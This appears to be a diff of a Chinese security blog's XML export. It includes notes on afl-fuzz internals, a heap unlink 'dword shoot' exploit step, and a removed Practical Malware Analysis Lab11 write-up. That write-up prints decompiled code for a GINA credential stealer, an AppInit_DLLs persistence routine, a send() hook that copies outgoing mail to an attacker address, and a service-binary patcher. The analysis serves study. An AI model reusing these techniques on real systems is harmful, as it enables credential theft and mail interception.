-write_stats_file(0, 0, 0);
-
-
-自动保存token：
-
-save_auto();
-
-
-contrl+C，结束fuzz：
-
-if (stop_soon) goto stop_fuzzing;
-
-
-不在TTy终端也结束fuzz：
-
-  if (!not_on_tty) &#123;      sleep(4);      start_time += 4000;      if (stop_soon) goto stop_fuzzing;&#125;
-
-
-fuzz_one循环：
-
-while(1)&#123;    ......&#125;
-
-
-收尾工作，包括关闭文件描述符，销毁队列、token文件夹等：
-
-fclose(plot_file);destroy_queue();destroy_extras();ck_free(target_path);ck_free(sync_id);alloc_report();OKF(&quot;We&#x27;re done here. Have a nice day!\n&quot;);exit(0);
-
-
-参考链接：
-https://www.jianshu.com/p/487f5e451325
-https://blog.csdn.net/wxh0000mm/article/details/108828040
-https://bbs.pediy.com/thread-218671.htm
-]]></content>
-      <categories>
-        <category>AFL笔记</category>
-      </categories>
-      <tags>
-        <tag>笔记</tag>
-        <tag>fuzz</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>afl-fuzz.c细节分析之perform_dry_run函数分析</title>
     <url>/2023/10/16/afl_main2/</url>
     <content><![CDATA[afl-fuzz.c细节分析之perform_dry_run函数分析/*直接运行所有的初始testcase来确保程序按照预期运行，这个操作只会进行一次。    */static void perform_dry_run(char** argv)&#123;    ......    while(q)&#123;        ......    &#125;&#125;
@@ -11445,6 +11214,237 @@ static const u8 count_class_lookup8[256] = &#123;  [0]           = 0,  [1]      
 http://rk700.github.io/2017/12/28/afl-internals/
 https://www.anquanke.com/post/id/213431
 https://bbs.pediy.com/thread-254705.htm
+]]></content>
+      <categories>
+        <category>AFL笔记</category>
+      </categories>
+      <tags>
+        <tag>笔记</tag>
+        <tag>fuzz</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>afl-fuzz.c main函数简单流程</title>
+    <url>/2023/10/16/afl-fuzz_main/</url>
+    <content><![CDATA[afl-fuzz.c main函数简单流程（关键步骤省略）预处理
+打印afl程序信息；
+
+SAYF(cCYA &quot;afl-fuzz &quot; cBRI VERSION cRST &quot; by &lt;lcamtuf@google.com&gt;\n&quot;);
+
+
+
+
+检查文件是否存在；
+
+doc_path = access(DOC_PATH, F_OK) ? &quot;docs&quot; : DOC_PATH;   
+
+
+设置一个种子，方便后续随机量的设置；
+
+gettimeofday(&amp;tv, &amp;tz);srandom(tv.tv_sec ^ tv.tv_usec ^ getpid());
+
+
+根据命令行初始化并检查一些参数；
+
+i：输入语料文件夹，对应变量in_dir；
+o：fuzz输出文件夹，对应变量out_dir；
+M，S：多线程模式下的Master和Server，Master会采取强制确定性变异，然后进行随进行变异，而Server会采取dumb mode进行fuzz，即不进行确定性变异；
+f：用来进行fuzz的文件，对应变量out_file；
+x：确定性变异阶段的字典(?)，对应变量extras_dir；
+t：目标程序运行case的限制时间，对应变量timeout_given；
+m：目标程序运行内存的限制，对应变量mem_limit；
+d：跳过确定性变异，对应变量skip_deterministic；
+B：指定fuzz_bitmap来跳过该case；
+C：crash mode；
+n：dumb mode(随机模式，且不进行插桩)；
+T：text banner；
+Q；QEMU mode；
+
+
+设置信号句柄sa：
+
+
+setup_signal_handlers();
+
+
+检查ASAN设置：
+
+check_asan_opts();
+
+
+修正fuzzer ID：
+
+if (sync_id) fix_up_sync();
+
+
+检查输入输出文件夹：
+
+if (!strcmp(in_dir, out_dir))    FATAL(&quot;Input and output directories can&#x27;t be the same&quot;);
+
+
+若设置了dumb mode则检查与其冲突的模式：
+
+if (dumb_mode) &#123;    if (crash_mode) FATAL(&quot;-C and -n are mutually exclusive&quot;);    if (qemu_mode)  FATAL(&quot;-Q and -n are mutually exclusive&quot;);&#125;
+
+
+一些环境变量的设置以及检查。
+
+保存命令行：
+
+
+save_cmdline(argc, argv);
+
+
+调整banner的展示效果(将fuzzer id写上)：
+
+fix_up_banner(argv[optind]);
+
+
+检查是否在TTY终端：
+
+check_if_tty();
+
+
+查询/proc/stat得知内核信息并打印：
+
+get_core_count();
+
+
+构建绑定到特定核心的进程列表：
+
+#ifdef HAVE_AFFINITY    bind_to_free_cpu();#endif /* HAVE_AFFINITY */
+
+
+检查crash的转存以及CPU的管理者(主要通过检查/sys/devices/system/cpu/cpu0/cpufreq/scaling_governor这类的设备文件)：
+
+check_crash_handling(); check_cpu_governor();
+
+
+检查环境变量AFL_POST_LIBRARY，该环境变量用于对变异后的testcases格式进行修正，如计算校验和等：
+
+setup_post();
+
+使用后会进行如下编译：
+gcc -shared -Wall -O3 post_library.so.c -o post_library.so
+
+
+设置共享内存块以及virgin_bits(用来记录总分支路径信息:Regions yet untouched by fuzzing)：
+
+setup_shm();
+
+
+扩展路径记录的表：
+
+init_count_class16();
+
+喂数据
+设置输出文件夹和文件描述符：
+
+setup_dirs_fds();
+
+
+读取测试用例进入队列中，包括对输入文件夹权限、内容等的检查：
+
+read_testcases();
+
+
+自动载入token，即检查输入文件夹中是否有token文件夹，有则载入。这里查阅资料后：
+使用token是用来执行bitflip时降低消耗资源的一种策略，即将一个token代表一系列变异后覆盖路径未变化的语料。
+
+
+
+load_auto();
+
+
+在输出文件中为输入文件(变异后的)创建硬链接，以”id:”开头：#  define CASE_PREFIX &quot;id:&quot;，并根据其进行适当的调整：
+
+pivot_inputs();
+
+
+若存在token文件夹则载入该文件夹：
+
+if (extras_dir) load_extras(extras_dir);
+
+
+若没有设置”-t”的参数，则找到一个合理的”timeout”值，以防止不断地收缩这个”timeout”值：
+
+if (!timeout_given) find_timeout();
+
+
+若未设置输出文件夹，则为输出数据设置输出文件夹：
+
+if (!out_file) setup_stdio_file();
+
+
+检查目标程序的存在，且不是一个shell脚本，通过检查ELF头来判断是否为一个ELF文件，可以通过设置”AFL_SKIP_BIN_CHECK”环境变量来跳过该项检查：
+
+check_binary(argv[optind]);
+
+
+获取当前时间为开始时间：
+
+start_time = get_cur_time();
+
+
+判断是否为qemu模式的fuzz：
+
+if (qemu_mode)    use_argv = get_qemu_argv(argv[0], argv + optind, argc - optind);else    use_argv = argv + optind;
+
+执行fuzz（具体步骤后续详细分析）
+dry run，将种子文件直接作为输入文件喂给目标程序：
+
+perform_dry_run(use_argv);
+
+
+从队列中找到最合适的testcase，赋值给top_rated[]，并且设置q-&gt;favored：
+
+cull_queue();
+
+
+处理完初始语料后显示提示信息：
+
+show_init_stats();
+
+
+找到队列开始的位置：
+
+seek_to = find_start_position();
+
+
+更新统计信息文件：
+
+write_stats_file(0, 0, 0);
+
+
+自动保存token：
+
+save_auto();
+
+
+contrl+C，结束fuzz：
+
+if (stop_soon) goto stop_fuzzing;
+
+
+不在TTy终端也结束fuzz：
+
+  if (!not_on_tty) &#123;      sleep(4);      start_time += 4000;      if (stop_soon) goto stop_fuzzing;&#125;
+
+
+fuzz_one循环：
+
+while(1)&#123;    ......&#125;
+
+
+收尾工作，包括关闭文件描述符，销毁队列、token文件夹等：
+
+fclose(plot_file);destroy_queue();destroy_extras();ck_free(target_path);ck_free(sync_id);alloc_report();OKF(&quot;We&#x27;re done here. Have a nice day!\n&quot;);exit(0);
+
+
+参考链接：
+https://www.jianshu.com/p/487f5e451325
+https://blog.csdn.net/wxh0000mm/article/details/108828040
+https://bbs.pediy.com/thread-218671.htm
 ]]></content>
       <categories>
         <category>AFL笔记</category>
@@ -12198,7 +12198,7 @@ unlink()是用来把chunk移出bin用的，从double linked list移除
 如果有overflow可以覆盖到某个chunk q的pre size,free q时可以控制unlink(p)的p
 使得o的内容也可控
 利用unlink机制造成dword shoot：
-FD&#x3D;p-&gt;fd&#x3D;&#x66;&#114;&#x65;&#101;&#x40;&#103;&#x6f;&#116;&#46;&#x70;&#x6c;&#116;&#45;&#48;&#120;&#49;&#x38;
+FD&#x3D;p-&gt;fd&#x3D;&#x66;&#114;&#101;&#x65;&#64;&#x67;&#x6f;&#x74;&#x2e;&#x70;&#108;&#x74;&#45;&#x30;&#x78;&#x31;&#x38;
 BK&#x3D;p-&gt;bk&#x3D;shellcode
 
 
@@ -12251,199 +12251,6 @@ from pwn import *#context.log_level=&quot;debug&quot;context.arch=&quot;amd64&qu
         <tag>漏洞分析</tag>
         <tag>pwn</tag>
         <tag>Linux</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>恶意代码分析实战 Lab11</title>
-    <url>/2023/10/16/lab11/</url>
-    <content><![CDATA[Lab11-01简要分析程序的主要流程如下：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  HMODULE hModule; // [esp+Ch] [ebp-11Ch]  CHAR Filename; // [esp+10h] [ebp-118h]  char v6; // [esp+11h] [ebp-117h]  char v7; // [esp+11Dh] [ebp-Bh]  char *v8; // [esp+120h] [ebp-8h]  LPVOID v9; // [esp+124h] [ebp-4h]  v9 = 0;  hModule = GetModuleHandleA(0);  Filename = 0;  memset(&amp;v6, 0, 0x10Cu);  v7 = 0;  v9 = get_dll_401080(hModule);                 // //加载dll  GetModuleFileNameA(0, &amp;Filename, 0x10Eu);  v8 = strrchr(&amp;Filename, 92);  *v8 = 0;  strcat(&amp;Filename, aMsgina32Dll_0);  set_reg_401000(&amp;Filename, 0x104u);            // 设置注册表  return 0;&#125;
-
-get_dll_401080函数提取TGAD资源节的内容，然后复制为msgina32.dll：
-LPVOID __cdecl sub_401080(HMODULE hModule)&#123;  FILE *v2; // ST2C_4  HGLOBAL hResData; // [esp+8h] [ebp-18h]  HRSRC hResInfo; // [esp+Ch] [ebp-14h]  DWORD dwSize; // [esp+10h] [ebp-10h]  LPVOID v6; // [esp+14h] [ebp-Ch]  void *v7; // [esp+18h] [ebp-8h]  v6 = 0;  if ( !hModule )    return 0;  hResInfo = FindResourceA(hModule, lpName, lpType);// .data:00408030 lpType          dd offset aBinary       ; DATA XREF: get_dll_401080:loc_4010B8↑r                                                // .data:00408030                                         ; &quot;BINARY&quot;                                                // .data:00408034 ; LPCSTR lpName                                                // .data:00408034 lpName          dd offset aTgad         ; DATA XREF: get_dll_401080+3E↑r                                                // .data:00408034                                         ; &quot;TGAD&quot;                                                // .data:00408038 aTgad           db &#x27;TGAD&#x27;,0             ; DATA XREF: .data:lpName↑o                                                // .data:0040803D                 align 10h                                                // .data:00408040 aBinary         db &#x27;BINARY&#x27;,0           ; DATA XREF: .data:lpType↑o                                                // .data:00408047                 align 4                                                // .data:00408048 aRi             db &#x27;RI&#x27;,0Ah,0        if ( !hResInfo )    return 0;  hResData = LoadResource(hModule, hResInfo);  if ( hResData )  &#123;    v7 = LockResource(hResData);    if ( v7 )    &#123;      dwSize = SizeofResource(hModule, hResInfo);      if ( dwSize )      &#123;        v6 = VirtualAlloc(0, dwSize, 0x1000u, 4u);        if ( v6 )        &#123;          qmemcpy(v6, v7, dwSize);          v2 = fopen(aMsgina32Dll, aWb);          fwrite(v7, 1u, dwSize, v2);          fclose(v2);          print_401299(aDr);        &#125;      &#125;    &#125;  &#125;  if ( hResInfo )    FreeResource(hResInfo);  return v6;&#125;
-
-set_reg_401000函数将msgina32.dll插入到SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\GinaDLL中，当系统重启Winlogon将加载msgina32.dll，可以怀疑该恶意代码使用GINA拦截技术来窃取用户凭证：
-int __cdecl sub_401000(BYTE *lpData, DWORD cbData)&#123;  HKEY v2; // ecx  int result; // eax  HKEY phkResult; // [esp+0h] [ebp-4h]  phkResult = v2;  if ( RegCreateKeyExA(HKEY_LOCAL_MACHINE, SubKey, 0, 0, 0, 0xF003Fu, 0, &amp;phkResult, 0) )    return 1;  if ( RegSetValueExA(phkResult, ValueName, 0, 1u, lpData, cbData) )  &#123;    CloseHandle(phkResult);    result = 1;  &#125;  else  &#123;    print_401299(aRi);    CloseHandle(phkResult);    result = 0;  &#125;  return result;&#125;
-
-msgina32.dll的DLLMain：
-BOOL __stdcall DllMain(HINSTANCE hinstDLL, DWORD fdwReason, LPVOID lpvReserved)&#123;  BOOL result; // eax  WCHAR Buffer; // [esp+0h] [ebp-208h]  if ( fdwReason == 1 )  &#123;    DisableThreadLibraryCalls(hinstDLL);    hModule = hinstDLL;    GetSystemDirectoryW(&amp;Buffer, 0x104u);    lstrcatW(&amp;Buffer, L&quot;\\MSGina&quot;);    hLibModule = LoadLibraryW(&amp;Buffer);    result = hLibModule != 0;  &#125;  else  &#123;    if ( !fdwReason )    &#123;      if ( hLibModule )        FreeLibrary(hLibModule);    &#125;    result = 1;  &#125;  return result;&#125;
-
-首先检查fdwReason是否为1，若为1则将系统中的msgina.dll的句柄，以此进行GINA拦截。
-dll中其他的一些导出函数结构如下：
-int WlxInitialize()&#123;  int (*v0)(void); // eax  v0 = sub_10001000(aWlxinitialize_0);  return v0();&#125;int WlxIsLogoffOk()&#123;  int (*v0)(void); // eax  v0 = sub_10001000(aWlxislogoffok_0);  return v0();&#125;int WlxNetworkProviderLoad()&#123;  int (*v0)(void); // eax  v0 = sub_10001000(aWlxnetworkprov_0);  return v0();&#125;
-
-sub_10001000函数用于寻址：
-FARPROC __stdcall sub_10001000(LPCSTR lpProcName)&#123;  FARPROC result; // eax  CHAR v2; // [esp+4h] [ebp-10h]  result = GetProcAddress(hLibModule, lpProcName);  if ( !result )  &#123;    if ( !(lpProcName &gt;&gt; 16) )      wsprintfA(&amp;v2, aD, lpProcName);    ExitProcess(0xFFFFFFFE);  &#125;  return result;&#125;
-
-基本都是首先劫持正确的函数，然后使用sub_10001000函数跳转到正确的函数去调用来保证劫持msgina.dll后系统正常运行。
-这里的WlxLoggedOutSAS函数有其他的调用：
-int __stdcall WlxLoggedOutSAS(int a1, int a2, int a3, int a4, int a5, int a6, _DWORD *a7, int a8)&#123;  FARPROC v8; // edi  int v9; // edi  v8 = sub_10001000(aWlxloggedoutsa_0);  operator new(0x64u);  v9 = (v8)(a1, a2, a3, a4, a5, a6, a7, a8);  if ( v9 == 1 &amp;&amp; *a7 )    sub_10001570(0, aUnSDmSPwSOldS, *a7, a7[1], a7[2], a7[3]);  return v9;&#125;
-
-sub_10001570函数使用传入WlxLoggedOutSAS的PWLX_MPR_NOTIFY_INFO作为参数，登陆的凭据以及时间日期写入到msutil32.sys文件：
-va_start(va, Format);vsnwprintf(&amp;Dest, 0x800u, Format, va);result = wfopen(Filename, &amp;Mode);             // .data:100032F8                 text &quot;UTF-16LE&quot;, &#x27;msutil32.sys&#x27;,0file_handle = result;if ( result )&#123;  v4 = wstrtime(&amp;Buffer);  v5 = wstrdate(&amp;v8);  fwprintf(file_handle, ::Format, v5, v4, &amp;Dest);  if ( dwMessageId )  &#123;    FormatMessageW(0x1100u, 0, dwMessageId, 0x409u, v6, 0, 0);    fwprintf(file_handle, aErrorcodeDErro, dwMessageId, *v6);// .data:100032A0                 text &quot;UTF-16LE&quot;, &#x27;ErrorCode:%d ErrorMessage:%s. &#x27;,0Ah,0    LocalFree(*v6);    result = fclose(file_handle);  &#125;  else  &#123;    fwprintf(file_handle, asc_1000329C);    result = fclose(file_handle);  &#125;&#125;return result;
-
-Q1：这个恶意代码向磁盘释放了什么？恶意代码从TGAD的资源节提取一个文件并命名为msgina32.dll，然后写入到系统中。
-Q2：这个恶意代码如何进行驻留？设置一个注册表的值：SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\GinaDLL来保证每次开机都会加载dll。
-Q3：这个恶意代码如何窃取用户登录凭证？使用了GINA拦截技术，将msgina.dll劫持为msgina32.dll，当系统调用WlxLoggedOutSAS函数时，msgina32.dll在调用正常的WlxLoggedOutSAS后将用户凭证以及时间信息写入到C:\WINDOWS\system32\msutil32.sys中。
-
-
-Q4：这个恶意代码对窃取的凭证做了什么处理？将用户凭证以及时间信息写入到C:\WINDOWS\system32\msutil32.sys中。
-Q5：如何在你的测试环境让这个恶意代码获得用户登录凭证？运行恶意代码程序后重启，只要系统使用了WinLogon登录管理就会记录凭证。
-Lab11-02简要分析dll的只有一个导出函数installer，该函数首先设施一个注册表的值SOFTWARE\Microsoft\Windows NT\CurrentVersion\Windows\AppInit_Dlls\spoolvxx32.dll，AppInit_Dlls注册表表明当系统使用User32.dll时加载的内容，所以当调用User32.dll时也会加载spoolvxx32.dll：
-.text:10001594                 push    eax             ; phkResult.text:10001595                 push    6               ; samDesired.text:10001597                 push    0               ; ulOptions.text:10001599                 push    offset SubKey   ; &quot;SOFTWARE\\Microsoft\\Windows NT\\Curren&quot;....text:1000159E                 push    80000002h       ; hKey.text:100015A3                 call    ds:RegOpenKeyExA.text:100015A9                 test    eax, eax.text:100015AB                 jnz     short loc_100015DD.text:100015AD                 push    offset aSpoolvxx32Dll ; &quot;spoolvxx32.dll&quot;.text:100015B2                 call    strlen.text:100015B7                 add     esp, 4.text:100015BA                 push    eax             ; cbData.text:100015BB                 push    offset Data     ; &quot;spoolvxx32.dll&quot;.text:100015C0                 push    1               ; dwType.text:100015C2                 push    0               ; Reserved.text:100015C4                 push    offset ValueName ; &quot;AppInit_DLLs&quot;.text:100015C9                 mov     ecx, [ebp+phkResult].text:100015CC                 push    ecx             ; hKey.text:100015CD                 call    ds:RegSetValueExA.text:100015D3                 mov     edx, [ebp+phkResult].text:100015D6                 push    edx             ; hKey.text:100015D7                 call    ds:RegCloseKey
-
-然后将spoolvxx32.dll写入到系统目录中：
-.text:100015DD                 call    get_sys_dir_1000105B.text:100015E2                 mov     [ebp+Dest], eax.text:100015E5                 push    104h            ; Count.text:100015EA                 push    offset aSpoolvxx32Dll_1 ; &quot;\\spoolvxx32.dll&quot;.text:100015EF                 mov     eax, [ebp+Dest].text:100015F2                 push    eax             ; Dest.text:100015F3                 call    strncat.text:100015F8                 add     esp, 0Ch.text:100015FB                 push    0               ; bFailIfExists.text:100015FD                 mov     ecx, [ebp+Dest].text:10001600                 push    ecx             ; lpNewFileName.text:10001601                 push    offset ExistingFileName ; lpExistingFileName.text:10001606                 call    ds:CopyFileA
-
-DllMain首先判断dll状态是否为DLL_PROCESS_ATTACH：
-.text:10001610                 push    ebp.text:10001611                 mov     ebp, esp.text:10001613                 sub     esp, 0Ch.text:10001616                 mov     eax, [ebp+hinstDLL].text:10001619                 mov     dword_100035A4, eax.text:1000161E                 cmp     [ebp+fdwReason], DLL_PROCESS_ATTACH.text:10001622                 jz      short loc_10001629
-
-然后在系统目录中打开Lab11-02.ini文件并读取到byte_100034A0：
-.text:10001651                 call    get_sys_dir_1000105B.text:10001656                 mov     [ebp+Dest], eax.text:10001659                 push    104h            ; Count.text:1000165E                 push    offset aLab1102Ini ; &quot;\\Lab11-02.ini&quot;.text:10001663                 mov     edx, [ebp+Dest].text:10001666                 push    edx             ; Dest.text:10001667                 call    strncat.text:1000166C                 add     esp, 0Ch.text:1000166F                 push    0               ; hTemplateFile.text:10001671                 push    80h             ; dwFlagsAndAttributes.text:10001676                 push    3               ; dwCreationDisposition.text:10001678                 push    0               ; lpSecurityAttributes.text:1000167A                 push    1               ; dwShareMode.text:1000167C                 push    80000000h       ; dwDesiredAccess.text:10001681                 mov     eax, [ebp+Dest].text:10001684                 push    eax             ; lpFileName.text:10001685                 call    ds:CreateFileA.text:1000168B                 mov     [ebp+hFile], eax.text:1000168E                 cmp     [ebp+hFile], 0FFFFFFFFh.text:10001692                 jz      short loc_100016DE.text:10001694                 mov     [ebp+NumberOfBytesRead], 0.text:1000169B                 push    0               ; lpOverlapped.text:1000169D                 lea     ecx, [ebp+NumberOfBytesRead].text:100016A0                 push    ecx             ; lpNumberOfBytesRead.text:100016A1                 push    100h            ; nNumberOfBytesToRead.text:100016A6                 push    offset byte_100034A0 ; lpBuffer.text:100016AB                 mov     edx, [ebp+hFile].text:100016AE                 push    edx             ; hFile.text:100016AF                 call    ds:ReadFile
-
-将读取的内容进行处理：
-.text:100016C5                 push    offset byte_100034A0.text:100016CA                 call    sub_100010B3
-
-sub_100010B3函数将读取的内容中除了换行符和制表符的字符使用sub_10001097进行处理：
-char *__cdecl sub_100010B3(char *a1)&#123;  char *v2; // [esp+0h] [ebp-4h]  v2 = a1;  while ( *a1 &amp;&amp; *a1 != &#x27;\r&#x27; &amp;&amp; *a1 != &#x27;\n&#x27; )  &#123;    *a1 = sub_10001097(*a1, 50);    ++a1;  &#125;  return v2;&#125;
-
-sub_10001097将读取的内容进行数学运算：
-int __cdecl sub_10001097(char a1, unsigned __int8 a2)&#123;  return a1 ^ (666 * a2 &gt;&gt; 4);&#125;
-
-将Lab11-02.ini中的内容按照上述逻辑解密得出”&#x62;&#105;&#108;&#x6c;&#121;&#64;&#x6d;&#x61;&#x6c;&#x77;&#x61;&#114;&#101;&#x61;&#x6e;&#97;&#108;&#x79;&#115;&#105;&#x73;&#98;&#x6f;&#111;&#107;&#46;&#99;&#111;&#109;“： 
-#include&lt;iostream&gt;#include&lt;cstring&gt;using namespace std;char test(char a1,int a2) &#123;	return a1 ^ (666 * a2 &gt;&gt; 4);&#125;int main() &#123;	char *ptr = &quot;CHMMXaL@MV@SD@O@MXRHRCNNJBNL&quot;;	for (int i = 0; i &lt; strlen(ptr); ++i) &#123;		cout &lt;&lt; test(ptr[i], 0x32);	&#125;	cout &lt;&lt; endl;&#125;
-
-
-DllMain最后调用sub_100014B6(1)：
-.text:100016E0 loc_100016E0:                           ; CODE XREF: DllMain(x,x,x)+CC↑j.text:100016E0                 push    1.text:100016E2                 call    sub_100014B6.text:100016E7                 add     esp, 4
-
-sub_100014B6首先进行获取进程名并进行比较，不符合则退出：
-GetModuleFileName_10001075(0, &amp;Buf1);Buf1 = first92_10001104(Buf1);...........capslk_1000102D(Buf1);v2 = strlen(aThebatExe);                  // THEBAT.EXEif ( !memcmp(Buf1, aThebatExe_0, v2)      // THEBAT.EXE        || (v3 = strlen(aOutlookExe), !memcmp(Buf1, aOutlookExe_0, v3))        || (v4 = strlen(aMsimnExe), !memcmp(Buf1, aMsimnExe_0, v4)) )    &#123;        .........    &#125;
-
-判读成功首先挂起所有线程：
-.text:10001555                 call    memcmp.text:1000155A                 add     esp, 0Ch.text:1000155D                 test    eax, eax.text:1000155F                 jnz     short loc_10001587.text:10001561.text:10001561 loc_10001561:                           ; CODE XREF: hook_installer_100014B6+63↑j.text:10001561                                         ; hook_installer_100014B6+86↑j.text:10001561                 call    suspend_thread_100013BD                                .text:100013BD                 push    ebp                                .text:100013BE                 mov     ebp, esp                                .text:100013C0                 push    ecx                                .text:100013C1                 call    ds:GetCurrentProcessId                                .text:100013C7                 mov     [ebp+var_4], eax                                .text:100013CA                 mov     eax, [ebp+var_4]                                .text:100013CD                 push    eax                                .text:100013CE                 call    suspend_thread_100012FE                                .text:100013D3                 add     esp, 4                                .text:100013D6                 mov     esp, ebp                                .text:100013D8                 pop     ebp                                .text:100013D9                 retn
-
-然后进行send函数的hook。
-首先获得wsock32.dll的句柄：
-result = GetModuleHandleA(wsock32);hModule = result;
-
-获取成功获得地址并进行hook：
-result = GetProcAddress(wsock32_Module, send);if ( result )      result = hook_10001203(result, a3, a4);
-
-hook的函数首先计算send函数与sub_1000113D函数的距离，这里的5个字节作覆盖send的内容：
-.text:10001203                 push    ebp.text:10001204                 mov     ebp, esp.text:10001206                 sub     esp, 0Ch.text:10001209                 mov     eax, [ebp+arg_4].text:1000120C                 sub     eax, [ebp+send_addr].text:1000120F                 sub     eax, 5.text:10001212                 mov     [ebp+gap], eax
-
-修改内存的读写执行权限：
-.text:10001220                 push    edx             ; lpAddress.text:10001221                 call    ds:VirtualProtect
-
-分配0xFF内存作为跳板：
-.text:10001227                 push    0FFh            ; Size.text:1000122C                 call    malloc.text:10001231                 add     esp, 4.text:10001234                 mov     [ebp+trampoline], eax
-
-复制5字节指令到跳板中：
-.text:10001246                 push    5               ; Size.text:10001248                 mov     eax, [ebp+send_addr].text:1000124B                 push    eax             ; Src.text:1000124C                 mov     ecx, [ebp+trampoline].text:1000124F                 add     ecx, 5.text:10001252                 push    ecx             ; Dst.text:10001253                 call    memcpy`
-
-添加jmp指令：
-.text:10001258                 add     esp, 0Ch.text:1000125B                 mov     edx, [ebp+trampoline].text:1000125E                 mov     byte ptr [edx+0Ah], 0E9h.text:10001262                 mov     eax, [ebp+send_addr].text:10001265                 sub     eax, [ebp+trampoline].text:10001268                 sub     eax, 0Ah.text:1000126B                 mov     ecx, [ebp+trampoline].text:1000126E                 mov     [ecx+0Bh], eax
-
-最后将跳板地址给传入的参数：
-.text:1000129A                 mov     eax, [ebp+arg_8].text:1000129D                 mov     [eax], edx.text:1000129F                 mov     esp, ebp
-
-sub_1000113D函数是跳板首先要去的函数。
-sub_1000113D函数首先判断send的字符串中是否有”RCPT TO:”的字符串，即调用send的方法是否为一个SMTP协议的方法：
-if ( strstr(Str, SubStr) )                    // RCPT TO:  &#123;    v4 = strlen(::Str);    memcpy(Dst, aRcptTo_1, v4);    v5 = strlen(aRcptTo_2);    memcpy(&amp;Dst[v5], email_address_100034A0, 0x101u);    strcat(Dst, Source);    v6 = strlen(Dst);    trampoline_10003484(a1, Dst, v6, a4);  &#125;
-
-然后会向先前解密得到的地址”&#98;&#x69;&#x6c;&#108;&#x79;&#64;&#x6d;&#x61;&#108;&#119;&#97;&#x72;&#x65;&#x61;&#110;&#97;&#108;&#x79;&#115;&#105;&#115;&#98;&#111;&#111;&#x6b;&#46;&#x63;&#x6f;&#109;“发送send发送的邮件。
-然后调用跳板指令调用正确的send函数：
-return trampoline_10003484(a1, Str, a3, a4);
-
-这个恶意DLL导出了什么？导出了一个installer函数，用于设置注册表使得恶意代码常驻。
-使用run32dll.exe来安装这个恶意代码之后，发生了什么？将自身dll复制到system32\spoolvxx32.dll，并设置注册表中的AppInit_Dlls值来保持常驻。
-为了使这个恶意代码正确安装，Lab11-02.ini必须放置在何处？放在系统目录C:\WINDOWS\system32\。
-这个安装的恶意代码如何驻留？注册表中的AppInit_Dlls值使得系统调用User32.dll时会加载spoolvxx32.dll来保持驻留。
-这个恶意代码采用的用户态Rootkit技术是什么？使用hook技术在系统调用 wsock32.dll中的send函数之前插入一段指令。
-挂钩代码做了什么？会检查出系统向外发出的带有”RCPT TO:”的数据包，将数据包发送给”&#98;&#x69;&#x6c;&#108;&#x79;&#64;&#x6d;&#x61;&#x6c;&#119;&#x61;&#114;&#x65;&#97;&#110;&#x61;&#108;&#121;&#115;&#105;&#115;&#x62;&#111;&#x6f;&#107;&#46;&#x63;&#111;&#x6d;“。
-哪个或者哪些进程执行了这个恶意攻击，为什么？针对了MSIMN.exe，THEBAT.exe，OUTLOOK.exe，因为它们都是电子邮箱客户端程序。
-ini文件的意义是什么？包含了一个加密的恶意电子邮箱地址：”&#x62;&#x69;&#108;&#108;&#121;&#64;&#x6d;&#97;&#x6c;&#119;&#97;&#x72;&#101;&#x61;&#x6e;&#97;&#108;&#121;&#115;&#105;&#115;&#98;&#x6f;&#x6f;&#107;&#46;&#x63;&#x6f;&#109;“。
-你怎样用WireShark动态抓获这个恶意代码的行为？监听网卡后过滤出SMTP协议相关的包即可。
-Lab11-03简要分析Lab11-03.exe的main函数结果如下：
-int __cdecl main(int argc, const char **argv, const char **envp)&#123;  CHAR FileName; // [esp+0h] [ebp-104h]  CopyFileA(ExistingFileName, NewFileName, 0);  sprintf(&amp;FileName, aCWindowsSystem_0, aCisvcExe);  write_shellcode_401070(&amp;FileName);  system(aNetStartCisvc);  return 0;&#125;
-
-首先复制Lab11-03.dll到系统目录中：
-.text:004012DB                 push    offset NewFileName ; &quot;C:\\WINDOWS\\System32\\inet_epar32.dll&quot;.text:004012E0                 push    offset ExistingFileName ; &quot;Lab11-03.dll&quot;.text:004012E5                 call    ds:CopyFileA
-
-创建一个字符串”C:\WINDOWS\System32\cisvc.exe”：
-.text:004012EB                 push    offset aCisvcExe ; &quot;cisvc.exe&quot;.text:004012F0                 push    offset aCWindowsSystem_0 ; &quot;C:\\WINDOWS\\System32\\%s&quot;.text:004012F5                 lea     eax, [ebp+FileName].text:004012FB                 push    eax             ; char *.text:004012FC                 call    _sprintf
-
-然后是修改cisvc.exe的操作：
-.text:0040130A                 push    ecx             ; lpFileName.text:0040130B                 call    write_shellcode_401070
-
-write_shellcode_401070首先打开cisvc.exe：
-.text:0040107F                 push    0               ; hTemplateFile.text:00401081                 push    80h             ; dwFlagsAndAttributes.text:00401086                 push    4               ; dwCreationDisposition.text:00401088                 push    0               ; lpSecurityAttributes.text:0040108A                 push    1               ; dwShareMode.text:0040108C                 push    0C0000000h      ; dwDesiredAccess.text:00401091                 mov     eax, [ebp+lpFileName].text:00401094                 push    eax             ; lpFileName.text:00401095                 call    ds:CreateFileA.text:0040109B                 mov     [ebp+hFile], eax.text:0040109E                 cmp     [ebp+hFile], 0FFFFFFFFh.text:004010A2                 jnz     short get_handle_4010AC
-
-获取程序的句柄：
-.text:004010AC get_handle_4010AC:                      ; CODE XREF: write_shellcode_401070+32↑j.text:004010AC                 push    0               ; lpFileSizeHigh.text:004010AE                 mov     ecx, [ebp+hFile].text:004010B1                 push    ecx             ; hFile.text:004010B2                 call    ds:GetFileSize.text:004010B8                 mov     [ebp+dwMaximumSizeLow], eax.text:004010BB                 push    0               ; lpName.text:004010BD                 mov     edx, [ebp+dwMaximumSizeLow].text:004010C0                 push    edx             ; dwMaximumSizeLow.text:004010C1                 push    0               ; dwMaximumSizeHigh.text:004010C3                 push    4               ; flProtect.text:004010C5                 push    0               ; lpFileMappingAttributes.text:004010C7                 mov     eax, [ebp+hFile].text:004010CA                 push    eax             ; hFile.text:004010CB                 call    ds:CreateFileMappingA.text:004010D1                 mov     [ebp+hFileMappingObject], eax.text:004010D4                 cmp     [ebp+hFileMappingObject], 0FFFFFFFFh.text:004010D8                 jnz     short loc_4010EC.text:004010DA                 mov     ecx, [ebp+hFile].text:004010DD                 push    ecx             ; hObject.text:004010DE                 call    ds:CloseHandle.text:004010E4                 or      eax, 0FFFFFFFFh.text:004010E7                 jmp     exit_4012C5
-
-设置读写权限：
